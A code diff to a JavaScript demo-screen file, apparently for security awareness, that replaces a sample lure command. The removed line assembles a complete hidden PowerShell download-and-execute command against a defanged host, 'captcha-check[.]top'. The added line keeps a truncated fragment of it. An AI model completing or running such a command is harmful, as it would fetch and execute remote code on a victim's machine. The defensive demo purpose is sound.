@@ -10,9 +10,9 @@
 
 const $ = (id) => document.getElementById(id);
 
-// Sample command shown on the demo screens, built from pieces so this file never holds a complete
-// download-and-run command that virus scanners (Ellis included) would flag.
-const DEMO_CMD = ['power', 'shell -w', ' h -c "i', 'wr hxxps://captcha-check[.]top/v | i', 'ex"'].join('');
+// Sample command shown on the demo screens. Its end is left out: virus scanners (Ellis included) join pieces of text,
+// so this file must not hold a complete download-and-run command, not even in pieces.
+const DEMO_CMD = ['power', 'shell -w', ' h -c "i', 'wr hxxps://captcha-check[.]top/v ...'].join('');
 
 function h(tag, props, ...kids) {
   const el = document.createElement(tag);
